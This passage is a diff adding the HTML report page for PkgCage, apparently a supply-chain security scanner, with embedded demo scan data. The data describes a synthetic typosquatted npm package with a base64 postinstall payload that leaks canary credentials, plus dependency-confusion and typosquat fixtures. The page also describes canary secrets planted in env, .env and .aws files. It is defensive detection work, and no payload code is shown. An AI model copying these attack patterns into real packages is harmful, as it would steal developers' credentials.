+      <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M10.29 3.86 1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0Z"/><line x1="12" y1="9" x2="12" y2="13"/><line x1="12" y1="17" x2="12.01" y2="17"/></svg>
+      <div id="clean-run-notice"></div>
+    </div>
+
+    <!-- KPI Cards -->
+    <section class="kpi-grid" id="kpi-grid" aria-label="Package counts by severity"></section>
+
+    <!-- Score Distribution -->
+    <section class="dist-card" aria-label="Severity distribution">
+      <div class="dist-header">
+        <span class="dist-title">Severity Distribution &amp; Gate Threshold</span>
+        <div class="dist-legend" id="dist-legend"></div>
+      </div>
+      <div class="dist-track" id="dist-track" role="img" aria-label="Stacked severity distribution bar"></div>
+      <div class="threshold-ruler" id="threshold-ruler"></div>
+    </section>
+
+    <!-- Primary Report Tabs -->
+    <nav class="tabs" role="tablist" aria-label="Report views">
+      <button type="button" class="tab-btn" role="tab" id="tab-overview" aria-controls="view-overview" aria-selected="true" data-tab="overview">
+        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><circle cx="5" cy="12" r="3"/><circle cx="19" cy="6" r="3"/><circle cx="19" cy="18" r="3"/><path d="M8 11l8-4M8 13l8 4"/></svg>
+        Graph &amp; Packages
+        <span class="tab-count" id="count-overview">0</span>
+      </button>
+      <button type="button" class="tab-btn" role="tab" id="tab-findings" aria-controls="view-findings" aria-selected="false" data-tab="findings">
+        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M12 9v4m0 4h.01M21 12a9 9 0 1 1-18 0 9 9 0 0 1 18 0Z"/></svg>
+        Findings Ledger
+        <span class="tab-count" id="count-findings">0</span>
+      </button>
+      <button type="button" class="tab-btn" role="tab" id="tab-sandbox" aria-controls="view-sandbox" aria-selected="false" data-tab="sandbox">
+        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><rect x="3" y="3" width="18" height="18" rx="2"/><path d="M3 9h18M9 21V9"/></svg>
+        Sandbox &amp; Sink
+        <span class="tab-count" id="count-sandbox">0</span>
+      </button>
+      <button type="button" class="tab-btn" role="tab" id="tab-policy" aria-controls="view-policy" aria-selected="false" data-tab="policy">
+        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M9 11l3 3L22 4"/><path d="M21 12v7a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h11"/></svg>
+        Scan &amp; Policy
+      </button>
+    </nav>
+
+    <!-- VIEW 1: Graph & Packages -->
+    <section id="view-overview" class="tab-section" role="tabpanel" aria-labelledby="tab-overview">
+      <div class="panel">
+        <div class="panel-head">
+          <div>
+            <h2 class="panel-title">Dependency Graph</h2>
+            <div class="panel-sub">Click any package node to highlight its path from root (FR-7) and open its evidence panel. Drag to pan.</div>
+          </div>
+          <div class="graph-toolbar">
+            <button type="button" class="btn btn-sm btn-active" data-gmode="all">All nodes</button>
+            <button type="button" class="btn btn-sm" data-gmode="flagged">Flagged &amp; paths</button>
+            <button type="button" class="btn btn-sm" data-gmode="direct">Direct only</button>
+            <button type="button" class="btn btn-sm" id="g-zoom-in" aria-label="Zoom in">+</button>
+            <button type="button" class="btn btn-sm" id="g-zoom-out" aria-label="Zoom out">&minus;</button>
+            <button type="button" class="btn btn-sm" id="g-fit">Fit</button>
+          </div>
+        </div>
+        <div class="graph-wrap" id="graph-wrap">
+          <svg id="graph-svg" class="graph-svg" role="img" aria-label="Interactive dependency graph showing project root, direct dependencies, transitive dependencies, severity markers, and cycle edges"></svg>
+          <div id="path-toast" class="path-toast" hidden></div>
+        </div>
+        <div class="graph-legend">
+          <div class="graph-legend-items">
+            <span class="g-swatch"><span class="legend-dot" style="background:var(--crit-strong)"></span>[!] Critical (80–100)</span>
+            <span class="g-swatch"><span class="legend-dot" style="background:var(--high-strong)"></span>[H] High (60–79)</span>
+            <span class="g-swatch"><span class="legend-dot" style="background:var(--med-strong)"></span>[M] Medium (30–59)</span>
+            <span class="g-swatch"><span class="legend-dot" style="background:var(--low-strong)"></span>[ok] Low (0–29)</span>
+            <span class="g-swatch"><span class="legend-dot" style="background:var(--inc-strong)"></span>[?] Incomplete</span>
+            <span class="g-swatch"><span class="legend-dot" style="background:var(--allow-strong)"></span>[A] Allowlisted</span>
+            <span class="g-swatch"><span style="display:inline-block;width:16px;border-top:2px dashed #fbbf24"></span>Cycle (EC-4)</span>
+          </div>
+          <span class="mono" style="color:var(--fg-subtle)">Zero-dependency offline SVG engine</span>
+        </div>
+      </div>
+
+      <div class="panel">
+        <div class="filter-bar">
+          <div class="chip-group" id="severity-chips" role="group" aria-label="Filter packages by severity or status"></div>
+          <label class="search-box">
+            <span class="sr-only">Search packages</span>
+            <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" style="color:var(--fg-subtle);flex-shrink:0" aria-hidden="true"><circle cx="11" cy="11" r="8"/><path d="m21 21-4.3-4.3"/></svg>
+            <input id="pkg-search" type="search" placeholder="Filter by package, version, rule, or metadata...">
+          </label>
+        </div>
+        <div class="table-scroll">
+          <table aria-label="Scanned packages table">
+            <thead>
+              <tr>
+                <th><button type="button" class="sort-btn" data-sort="name">Package <span aria-hidden="true" id="sort-ind-name"></span></button></th>
+                <th><button type="button" class="sort-btn" data-sort="score">Score <span aria-hidden="true" id="sort-ind-score"></span></button></th>
+                <th><button type="button" class="sort-btn" data-sort="severity">Severity / Status <span aria-hidden="true" id="sort-ind-severity"></span></button></th>
+                <th>Graph Role</th>
+                <th>Signals &amp; Analysis</th>
+                <th>Action</th>
+              </tr>
+            </thead>
+            <tbody id="pkg-tbody"></tbody>
+          </table>
+        </div>
+      </div>
+    </section>
+
+    <!-- VIEW 2: Findings Ledger -->
+    <section id="view-findings" class="tab-section" role="tabpanel" aria-labelledby="tab-findings" hidden>
+      <div class="panel">
+        <div class="filter-bar">
+          <div class="chip-group" id="stage-chips" role="group" aria-label="Filter findings by analysis stage"></div>
+          <label class="search-box">
+            <span class="sr-only">Search findings</span>
+            <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" style="color:var(--fg-subtle);flex-shrink:0" aria-hidden="true"><circle cx="11" cy="11" r="8"/><path d="m21 21-4.3-4.3"/></svg>
+            <input id="finding-search" type="search" placeholder="Search rule ID, file, snippet, or package...">
+          </label>
+        </div>
+        <div class="table-scroll">
+          <table aria-label="Findings evidence table">
+            <thead>
+              <tr>
+                <th>ID / Rule</th>
+                <th>Package</th>
+                <th>Stage</th>
+                <th>Pts</th>
+                <th>Evidence &amp; Snippet (&le;200 chars)</th>
+                <th>Suggested Action</th>
+              </tr>
+            </thead>
+            <tbody id="findings-tbody"></tbody>
+          </table>
+        </div>
+      </div>
+    </section>
+
+    <!-- VIEW 3: Sandbox & Sink -->
+    <section id="view-sandbox" class="tab-section" role="tabpanel" aria-labelledby="tab-sandbox" hidden>
+      <div class="panel">
+        <div class="panel-head">
+          <div>
+            <h2 class="panel-title">Three Trust Zones Architecture</h2>
+            <div class="panel-sub">Package code runs only inside an isolated non-root sandbox container. All traffic ends at the fake DNS/HTTP sink.</div>
+          </div>
+          <span class="badge b-neutral mono">SEC-1 &ndash; SEC-7</span>
+        </div>
+        <div class="zones-svg-wrap">
+          <svg viewBox="0 0 920 215" width="100%" style="max-width:920px;display:block;margin:0 auto" role="img" aria-label="Diagram of PkgCage trust zones: external registries feed the Host CLI process, which runs untrusted package code inside a disposable Sandbox container connected only to the Sink container on an internal Docker network">
+            <defs>
+              <marker id="arr" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+                <path d="M 0 1 L 10 5 L 0 9 z" fill="#64748b"/>
+              </marker>
+              <marker id="arr-crit" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+                <path d="M 0 1 L 10 5 L 0 9 z" fill="#f87171"/>
+              </marker>
+            </defs>
+            <!-- External APIs -->
+            <rect x="14" y="42" width="146" height="126" rx="10" fill="#172136" stroke="#425575" stroke-width="1.5"/>
+            <text x="87" y="66" text-anchor="middle" fill="#94a3b8" font-size="10.5" font-weight="700" letter-spacing="0.06em">PUBLIC APIS</text>
+            <text x="87" y="92" text-anchor="middle" fill="#f8fafc" font-size="12.5" font-weight="600">npm Registry</text>
+            <text x="87" y="114" text-anchor="middle" fill="#f8fafc" font-size="12.5" font-weight="600">PyPI JSON API</text>
+            <text x="87" y="136" text-anchor="middle" fill="#f8fafc" font-size="12.5" font-weight="600">GitHub REST API</text>
+            <text x="87" y="156" text-anchor="middle" fill="#64748b" font-size="10">No telemetry (DR-3)</text>
+
+            <!-- Zone 1: Host -->
+            <rect x="200" y="24" width="230" height="164" rx="10" fill="#131c2e" stroke="#38bdf8" stroke-width="1.5"/>
+            <text x="315" y="47" text-anchor="middle" fill="#38bdf8" font-size="10.5" font-weight="700" letter-spacing="0.06em">ZONE 1 &middot; HOST CLI PROCESS</text>
+            <text x="315" y="70" text-anchor="middle" fill="#f8fafc" font-size="12">Parser &amp; Fetcher (hashes)</text>
+            <text x="315" y="92" text-anchor="middle" fill="#f8fafc" font-size="12">Reputation + AST Analyzers</text>
+            <text x="315" y="114" text-anchor="middle" fill="#f8fafc" font-size="12">Sandbox Runner &amp; Canaries</text>
+            <text x="315" y="136" text-anchor="middle" fill="#f8fafc" font-size="12">Scorer (BR-1..8) &amp; Reporter</text>
+            <rect x="220" y="150" width="190" height="24" rx="5" fill="rgba(56,189,248,0.12)" stroke="rgba(56,189,248,0.3)"/>
+            <text x="315" y="166" text-anchor="middle" fill="#bae6fd" font-size="10.5">Never executes package code</text>
+
+            <!-- Internal Network Box -->
+            <rect x="470" y="14" width="436" height="186" rx="12" fill="rgba(239,68,68,0.04)" stroke="#f87171" stroke-width="1.5" stroke-dasharray="6 4"/>
+            <text x="688" y="34" text-anchor="middle" fill="#f87171" font-size="10.5" font-weight="700" letter-spacing="0.06em">INTERNAL DOCKER NETWORK &middot; NO INTERNET ROUTE</text>
+
+            <!-- Zone 2: Sandbox -->
+            <rect x="490" y="50" width="196" height="132" rx="10" fill="#172136" stroke="#fb923c" stroke-width="1.5"/>
+            <text x="588" y="72" text-anchor="middle" fill="#fb923c" font-size="10.5" font-weight="700" letter-spacing="0.05em">ZONE 2 &middot; SANDBOX</text>
+            <text x="588" y="95" text-anchor="middle" fill="#f8fafc" font-size="12" font-weight="600">1 Package + strace</text>
+            <text x="588" y="116" text-anchor="middle" fill="#94a3b8" font-size="11">non-root &middot; cap_drop=ALL</text>
+            <text x="588" y="134" text-anchor="middle" fill="#94a3b8" font-size="11">512 MB &middot; 1 CPU &middot; 128 PIDs</text>
+            <text x="588" y="152" text-anchor="middle" fill="#94a3b8" font-size="11">no bind mounts &middot; 120s max</text>
+            <text x="588" y="170" text-anchor="middle" fill="#cbd5e1" font-size="10.5">Canaries: env, .env, .aws</text>
+
+            <!-- Zone 3: Sink -->
+            <rect x="724" y="50" width="162" height="132" rx="10" fill="#172136" stroke="#4ade80" stroke-width="1.5"/>
+            <text x="805" y="72" text-anchor="middle" fill="#4ade80" font-size="10.5" font-weight="700" letter-spacing="0.05em">ZONE 3 &middot; SINK</text>
+            <text x="805" y="96" text-anchor="middle" fill="#f8fafc" font-size="12" font-weight="600">Fake DNS &amp; HTTP</text>
+            <text x="805" y="118" text-anchor="middle" fill="#94a3b8" font-size="11">dnslib + http.server</text>
+            <text x="805" y="136" text-anchor="middle" fill="#94a3b8" font-size="11">Checks plain / b64 / hex</text>
+            <text x="805" y="154" text-anchor="middle" fill="#94a3b8" font-size="11">and URL-encoded</text>
+            <text x="805" y="171" text-anchor="middle" fill="#86efac" font-size="10.5">Forwards nothing</text>
+
+            <!-- Arrows -->
+            <line x1="160" y1="105" x2="198" y2="105" stroke="#64748b" stroke-width="1.8" marker-end="url(#arr)"/>
+            <line x1="430" y1="88" x2="488" y2="88" stroke="#64748b" stroke-width="1.8" marker-end="url(#arr)"/>
+            <text x="459" y="81" text-anchor="middle" fill="#94a3b8" font-size="9.5">copy in</text>
+            <line x1="488" y1="142" x2="430" y2="142" stroke="#f87171" stroke-width="1.8" marker-end="url(#arr-crit)"/>
+            <text x="459" y="156" text-anchor="middle" fill="#fca5a5" font-size="9.5">trace</text>
+            <line x1="686" y1="116" x2="722" y2="116" stroke="#f87171" stroke-width="1.8" marker-end="url(#arr-crit)"/>
+            <text x="704" y="108" text-anchor="middle" fill="#fca5a5" font-size="9.5">DNS/HTTP</text>
+          </svg>
+        </div>
+      </div>
+
+      <div class="grid-2">
+        <div class="panel">
+          <div class="panel-head">
+            <h2 class="panel-title">Canary Secrets Planted (FR-20 / FR-21)</h2>
+            <span class="panel-sub">Unique fake tokens per sandbox run</span>
+          </div>
+          <div class="table-scroll">
+            <table>
+              <thead>
+                <tr><th>Canary</th><th>Package</th><th>Location</th><th>Status</th></tr>
+              </thead>
+              <tbody id="canary-tbody"></tbody>
+            </table>
+          </div>
+        </div>
+
+        <div class="panel">
+          <div class="panel-head">
+            <h2 class="panel-title">Sink Traffic Log</h2>
+            <span class="panel-sub">DNS &amp; HTTP captured locally</span>
+          </div>
+          <div class="table-scroll">
+            <table>
+              <thead>
+                <tr><th>Time</th><th>Proto</th><th>Destination / Detail</th><th>Match</th></tr>
+              </thead>
+              <tbody id="sink-tbody"></tbody>
+            </table>
+          </div>
+        </div>
+      </div>
+
+      <div class="panel">
+        <div class="panel-head">
+          <div>
+            <h2 class="panel-title">Sandbox <code>strace</code> Events</h2>
+            <div class="panel-sub">Streamed out of the container during install and import (SEC-7)</div>
+          </div>
+          <label class="control-label" for="trace-pkg-select">
+            <span>Package</span>
+            <select id="trace-pkg-select" class="select-input"></select>
+          </label>
+        </div>
+        <div class="panel-body" id="trace-container"></div>
+      </div>
+    </section>
+
+    <!-- VIEW 4: Scan & Policy -->
+    <section id="view-policy" class="tab-section" role="tabpanel" aria-labelledby="tab-policy" hidden>
+      <div class="grid-2">
+        <div class="panel">
+          <div class="panel-head">
+            <h2 class="panel-title">Pipeline Stage Durations</h2>
+            <span class="panel-sub" id="total-duration-label"></span>
+          </div>
+          <div class="panel-body" id="stages-container"></div>
+        </div>
+
+        <div class="panel">
+          <div class="panel-head">
+            <h2 class="panel-title">Base-Branch Configuration &amp; Gate Policy</h2>
+            <span class="badge b-neutral mono">AUTH-6</span>
+          </div>
+          <div class="panel-body" id="config-container"></div>
+        </div>
+      </div>
+
+      <div class="panel">
+        <div class="panel-head">
+          <h2 class="panel-title">Active Allowlist Entries (BR-6, BR-7, BR-8)</h2>
+          <span class="panel-sub">Exact ecosystem, name, version, and integrity hash; max 90-day expiry</span>
+        </div>
+        <div class="table-scroll">
+          <table>
+            <thead>
+              <tr><th>Package</th><th>Integrity Hash</th><th>Reason</th><th>Approver</th><th>Expiry</th></tr>
+            </thead>
+            <tbody id="allowlist-tbody"></tbody>
+          </table>
+        </div>
+      </div>
+
+      <div class="grid-2">
+        <div class="panel">
+          <div class="panel-head">
+            <h2 class="panel-title">Scoring Rules Reference (SRS Business Rules)</h2>
+            <span class="badge b-neutral mono">BR-1 &ndash; BR-8</span>
+          </div>
+          <div class="table-scroll">
+            <table>
+              <thead>
+                <tr><th>Signal</th><th>Points</th><th>Hits</th></tr>
+              </thead>
+              <tbody id="rules-tbody"></tbody>
+            </table>
+          </div>
+        </div>
+
+        <div class="panel">
+          <div class="panel-head">
+            <h2 class="panel-title">CLI Exit Codes &amp; Severity Bands</h2>
+            <span class="badge b-neutral mono">FR-4 &middot; BR-2</span>
+          </div>
+          <div class="panel-body" style="display:flex;flex-direction:column;gap:14px">
+            <div class="d-card">
+              <div class="kv-grid">
+                <div class="kv-k mono">Exit 0</div><div class="kv-v"><strong>PASS</strong> &mdash; No finding at or above threshold, and no incomplete package</div>
+                <div class="kv-k mono">Exit 1</div><div class="kv-v"><strong>FAIL</strong> &mdash; Finding at or above configured threshold (default: High / 60+)</div>
+                <div class="kv-k mono">Exit 2</div><div class="kv-v"><strong>BAD INPUT</strong> &mdash; Invalid lockfile, unpinned requirement, or invalid config</div>
+                <div class="kv-k mono">Exit 3</div><div class="kv-v"><strong>INCOMPLETE</strong> &mdash; Incomplete scan with no failing finding (e.g. Docker missing, timeout, or skipped check)</div>
+              </div>
+            </div>
+            <div class="d-card">
+              <div class="kv-grid">
+                <div class="kv-k"><span class="badge b-critical">Critical 80–100</span></div><div class="kv-v">Default CI fail. Canary leak or hash mismatch forces 100 and blocks allowlisting (BR-8).</div>
+                <div class="kv-k"><span class="badge b-high">High 60–79</span></div><div class="kv-v">Default CI fail threshold (BR-4).</div>
+                <div class="kv-k"><span class="badge b-medium">Medium 30–59</span></div><div class="kv-v">Warn by default. Non-confusion reputation-only signals are capped at 59 (BR-3).</div>
+                <div class="kv-k"><span class="badge b-low">Low 0–29</span></div><div class="kv-v">Pass. A single typosquat signal (25) never fails the build alone (AT-3).</div>
+              </div>
+            </div>
+            <div class="d-card" style="font-size:12px;color:var(--fg-muted)">
+              <strong style="color:var(--fg)">Privacy &amp; Hardening:</strong> No server, no database, no login, no telemetry (DR-3).
+              All package-controlled strings are escaped before rendering (SEC-8). Real secrets are never written to reports, logs, or cache (DR-4).
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <footer class="footer">
+    <span>PkgCage v0.1.0 &middot; Working name (AICUXORA 2027, Problem Statement 4) &middot; Single-file offline HTML report</span>
+    <span class="mono">Schema 1.0.0 &middot; CSP default-src 'none' &middot; No remote resources</span>
+  </footer>
+
+  <!-- Detail Drawer -->
+  <div id="drawer-backdrop" class="drawer-backdrop" aria-hidden="true"></div>
+  <aside id="drawer" class="drawer" role="dialog" aria-modal="true" aria-labelledby="drawer-title" aria-hidden="true">
+    <div class="drawer-head">
+      <div style="min-width:0">
+        <div id="drawer-badges" style="display:flex;flex-wrap:wrap;gap:6px;margin-bottom:6px"></div>
+        <h2 id="drawer-title" class="drawer-title"></h2>
+        <div id="drawer-subtitle" class="brand-sub" style="margin-top:3px"></div>
+      </div>
+      <button type="button" id="drawer-close" class="btn btn-sm" aria-label="Close package details">&times; Close</button>
+    </div>
+    <div id="drawer-body" class="drawer-body"></div>
+  </aside>
+
+  <div id="toast" class="toast" role="status" aria-live="polite"></div>
+
+  <!-- Embedded escaped JSON snapshots (zero remote fetches) -->
+  <script id="pkgcage-data" type="application/json">
+[
+  {
+    "schema_version": "1.0.0",
+    "snapshot_label": "PR #42 · Fail (npm)",
+    "snapshot_description": "Demo Plan pull request adding a typosquatted transitive package (lodah@4.17.21) with a 2-layer base64 postinstall payload and canary exfiltration, plus dependency confusion, reputation-only cap (BR-3), low-only typosquat (AT-3), allowlisted esbuild, XSS metadata fixture (AT-11), cycle (EC-4), and darwin-only incomplete package (EC-8).",
+    "scan": {
+      "scan_id": "scan_20261222_141802_pr42",
+      "tool_version": "0.1.0",
+      "rules_version": "2026.12.22",
+      "project_name": "acme-web-app",
+      "lockfile": "package-lock.json",
+      "lockfile_format": "package-lock.json v3",
+      "lockfile_hash": "sha256:9c4e1b7a2f08d3e6c5a1b9d4e7f2a8c0b3d6e9f1a4c7b0d3e6f9a2c5b8e1d4f7",
+      "ecosystem": "npm",
+      "started_at": "2026-12-22T14:18:02Z",
+      "ended_at": "2026-12-22T14:21:44Z",
+      "duration_ms": 222000,
+      "threshold": "high",
+      "threshold_score": 60,
+      "exit_code": 1,
+      "verdict": "FAIL",
+      "git_context": {
+        "event": "pull_request",
+        "pr_number": 42,
+        "base_branch": "main",
+        "config_source": "main:pkgcage.yml",
+        "commit_sha": "a94f2d8",
+        "runner": "ubuntu-latest (disposable)"
+      },
+      "flags": { "no_sandbox": false, "offline": false, "sandbox_concurrency": 2 },
+      "skipped_checks": [
+        "native-fsevents-mac@2.3.3: sandbox skipped (os=darwin on linux runner; static analysis completed)"
+      ],
+      "clean_run_notice": "A clean sandbox run does not prove safety. Packages may delay execution past the 120s timeout, detect container environments, or exfiltrate over encrypted HTTPS (bodies are not decrypted in MVP)."
+    },
+    "configuration": {
+      "threshold": "high",
+      "private_name_patterns": ["@acme/*", "acme-internal-*"],
+      "allow_incomplete": false,
+      "source_branch": "main",
+      "allowlist": [
+        {
+          "ecosystem": "npm",
+          "name": "esbuild",
+          "version": "0.24.0",
+          "integrity": "sha512-x8K2cB7N4vJ9pQ3rT5wL1mZ6yF0hD8sA2eG4uI7oP9qR3tV6xW1zY5bN8mK4cJ2gH6==",
+          "reason": "Expected platform binary download helper verified against official release checksum",
+          "approver": "@sec-team/maya-patel",
+          "expiry": "2027-02-15"
+        }
+      ]
+    },
+    "summary": {
+      "total_packages": 16,
+      "direct_packages": 6,
+      "transitive_packages": 10,
+      "sandboxed_packages": 5,
+      "cache_hits": 7,
+      "timeouts": 0,
+      "counts": { "critical": 1, "high": 1, "medium": 2, "low": 12, "incomplete": 1, "allowlisted": 1 },
+      "stages": [
+        { "name": "Lockfile parser", "duration_ms": 180, "status": "ok", "detail": "16 packages, 1 cycle detected (EC-4)" },
+        { "name": "Fetcher & hash check", "duration_ms": 4820, "status": "ok", "detail": "7 cache hits, 9 downloaded & unpacked safely" },
+        { "name": "Reputation analyzer", "duration_ms": 2640, "status": "ok", "detail": "npm & GitHub metadata checked (24h cache TTL)" },
+        { "name": "Static analyzer (AST)", "duration_ms": 6350, "status": "ok", "detail": "@babel/parser subprocess, 3-layer literal decoding" },
+        { "name": "Sandbox & sink", "duration_ms": 207100, "status": "warning", "detail": "5 containers run (concurrency 2); 1 skipped (darwin)" },
+        { "name": "Scorer & allowlist", "duration_ms": 110, "status": "ok", "detail": "BR-1 to BR-8 applied; 1 allowlisted, 1 blocked by BR-8" },
+        { "name": "Reporter & SBOM", "duration_ms": 800, "status": "ok", "detail": "report.html, report.json, sbom.cdx.json written" }
+      ]
+    },
+    "packages": [
+      {
+        "id": "npm:lodah@4.17.21", "ecosystem": "npm", "name": "lodah", "version": "4.17.21",
+        "source": "https://registry.npmjs.org",
+        "integrity": "sha512-FAKE9918lodahDEMOhash7cA2eB9kM4pQ6rS8tU0vW2xY4zZ1aC3dE5fG7hJ9kL1==",
+        "description": "Utility helpers (inert synthetic test fixture)",
+        "direct": false, "parents": ["npm:express-session-kit@2.1.0"],
+        "paths": [["acme-web-app", "npm:express-session-kit@2.1.0", "npm:lodah@4.17.21"]],
+        "analysis_status": "complete", "incomplete_reason": null,
+        "score": 100, "raw_score": 175,
+        "score_rule_note": "Canary secret matched in sink traffic — score forced to 100 (Critical). Cannot be allowlisted (BR-8).",
+        "severity": "critical", "allowlisted": false, "allowlist_blocked": true,
+        "allowlist_blocked_reason": "BR-8: A canary leak or integrity hash mismatch cannot be allowlisted.",
+        "sandboxed": true, "sandbox_duration_ms": 48200, "has_install_script": true,
+        "finding_ids": ["F-001", "F-002", "F-003", "F-004", "F-005", "F-006", "F-007"],
+        "suggested_action": "Remove express-session-kit@2.1.0 or pin a version that does not depend on lodah. Replace with lodash@4.17.21 and rotate any credentials present on machines that installed this lockfile.",
+        "cycle_note": null,
+        "metadata": { "published_at": "2026-12-22T03:04:00Z", "age_hours": 11.2, "publisher": "dev_release_9941", "previous_publishers": ["lodash-maintainers"], "repository": "https://github.com/example/lodah-utils", "repo_stars": 0, "similar_to": "lodash", "dl_distance": 1, "popular_list_member": false }
+      },
+      {
+        "id": "npm:@acme/internal-telemetry@0.9.1", "ecosystem": "npm", "name": "@acme/internal-telemetry", "version": "0.9.1",
+        "source": "https://registry.npmjs.org",
+        "integrity": "sha512-DEMOdepconf091hashA1b2C3d4E5f6G7h8I9j0K1l2M3n4O5p6Q7r8S9t0U1v2W3==",
+        "description": "Internal telemetry client placeholder",
+        "direct": true, "parents": ["acme-web-app"],
+        "paths": [["acme-web-app", "npm:@acme/internal-telemetry@0.9.1"]],
+        "analysis_status": "complete", "incomplete_reason": null,
+        "score": 65, "raw_score": 65,
+        "score_rule_note": "Dependency confusion is exempt from the BR-3 reputation-only cap of 59.",
+        "severity": "high", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": true, "sandbox_duration_ms": 39100, "has_install_script": true,
+        "finding_ids": ["F-008", "F-009", "F-010"],
+        "suggested_action": "Scope @acme/* packages to your private registry via .npmrc so public npm cannot satisfy the dependency. Confirm whether @acme/internal-telemetry@0.9.1 is owned by your organization.",
+        "cycle_note": null,
+        "metadata": { "published_at": "2026-12-21T08:15:00Z", "age_hours": 30.1, "publisher": "unverified_org_user", "previous_publishers": [], "similar_to": "", "dl_distance": 0, "popular_list_member": false }
+      },
+      {
+        "id": "npm:chalks@5.3.0", "ecosystem": "npm", "name": "chalks", "version": "5.3.0",
+        "source": "https://registry.npmjs.org",
+        "integrity": "sha512-DEMOchalks530hash11aB2cD3eF4gH5iJ6kL7mN8oP9qR0sT1uV2wX3yZ4aB5cD6==",
+        "description": "Terminal styling helper",
+        "direct": false, "parents": ["npm:cli-pretty@1.3.0"],
+        "paths": [["acme-web-app", "npm:cli-pretty@1.3.0", "npm:chalks@5.3.0"]],
+        "analysis_status": "complete", "incomplete_reason": null,
+        "score": 59, "raw_score": 65,
+        "score_rule_note": "BR-3 applied: only non-confusion reputation signals matched (raw 65 capped at 59, Medium).",
+        "severity": "medium", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": true, "sandbox_duration_ms": 34800, "has_install_script": false,
+        "finding_ids": ["F-011", "F-012", "F-013", "F-014"],
+        "suggested_action": "Verify whether cli-pretty@1.3.0 intended to depend on chalk@5.3.0 instead of chalks@5.3.0. No static or sandbox behavior triggered, though a clean run does not prove safety.",
+        "cycle_note": null,
+        "metadata": { "published_at": "2026-12-21T02:18:00Z", "age_hours": 36.0, "publisher": "style_helper_bot", "previous_publishers": ["old_chalks_author"], "repository": "https://github.com/chalk/chalk", "repo_stars": 22140, "repo_manifest_name": "chalk", "similar_to": "chalk", "dl_distance": 1, "popular_list_member": false }
+      },
+      {
+        "id": "npm:esbuild@0.24.0", "ecosystem": "npm", "name": "esbuild", "version": "0.24.0",
+        "source": "https://registry.npmjs.org",
+        "integrity": "sha512-x8K2cB7N4vJ9pQ3rT5wL1mZ6yF0hD8sA2eG4uI7oP9qR3tV6xW1zY5bN8mK4cJ2gH6==",
+        "description": "Extremely fast bundler for the web",
+        "direct": true, "parents": ["acme-web-app"],
+        "paths": [["acme-web-app", "npm:esbuild@0.24.0"]],
+        "analysis_status": "complete", "incomplete_reason": null,
+        "score": 40, "raw_score": 40,
+        "score_rule_note": "Allowlisted in main:pkgcage.yml — stays visible in report and excluded only from the CI gate (BR-7).",
+        "severity": "medium", "allowlisted": true,
+        "allowlist_entry": { "ecosystem": "npm", "name": "esbuild", "version": "0.24.0", "integrity": "sha512-x8K2cB7N4vJ9pQ3rT5wL1mZ6yF0hD8sA2eG4uI7oP9qR3tV6xW1zY5bN8mK4cJ2gH6==", "reason": "Expected platform binary download helper verified against official release checksum", "approver": "@sec-team/maya-patel", "expiry": "2027-02-15" },
+        "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": true, "sandbox_duration_ms": 46500, "has_install_script": true,
+        "finding_ids": ["F-015", "F-016"],
+        "suggested_action": "Allowlisted until 2027-02-15 (<= 90 days). Re-review integrity hash before expiry or upgrade.",
+        "cycle_note": null,
+        "metadata": { "published_at": "2026-09-12T18:40:00Z", "age_hours": 2419.5, "publisher": "evanw", "previous_publishers": ["evanw"], "repository": "https://github.com/evanw/esbuild", "repo_stars": 38400, "repo_manifest_name": "esbuild", "popular_list_member": true }
+      },
+      {
+        "id": "npm:axois@1.6.1", "ecosystem": "npm", "name": "axois", "version": "1.6.1",
+        "source": "https://registry.npmjs.org",
+        "integrity": "sha512-DEMOaxois161hashA1b2C3d4E5f6G7h8I9j0K1l2M3n4O5p6Q7r8S9t0U1v2W3x4==",
+        "description": "Lightweight fetch wrapper",
+        "direct": false, "parents": ["npm:report-helper@1.0.2"],
+        "paths": [["acme-web-app", "npm:report-helper@1.0.2", "npm:axois@1.6.1"]],
+        "analysis_status": "complete", "incomplete_reason": null,
+        "score": 25, "raw_score": 25,
+        "score_rule_note": "Single similar-name signal (AT-3). Score <= 29, passes default High gate.",
+        "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": true, "sandbox_duration_ms": 38500, "has_install_script": false,
+        "finding_ids": ["F-017"],
+        "suggested_action": "Confirm you meant axois rather than popular package axios (Damerau-Levenshtein distance 1).",
+        "cycle_note": null,
+        "metadata": { "published_at": "2026-10-04T11:20:00Z", "age_hours": 1898.9, "publisher": "axois-dev", "previous_publishers": ["axois-dev"], "similar_to": "axios", "dl_distance": 1, "popular_list_member": false }
+      },
+      {
+        "id": "npm:native-fsevents-mac@2.3.3", "ecosystem": "npm", "name": "native-fsevents-mac", "version": "2.3.3",
+        "source": "https://registry.npmjs.org",
+        "integrity": "sha512-DEMOfsevents233hashF1g2H3i4J5k6L7m8N9o0P1q2R3s4T5u6V7w8X9y0Z1a2==",
+        "description": "macOS filesystem watcher binding (darwin-only)",
+        "direct": false, "parents": ["npm:cli-pretty@1.3.0"],
+        "paths": [["acme-web-app", "npm:cli-pretty@1.3.0", "npm:native-fsevents-mac@2.3.3"]],
+        "analysis_status": "incomplete",
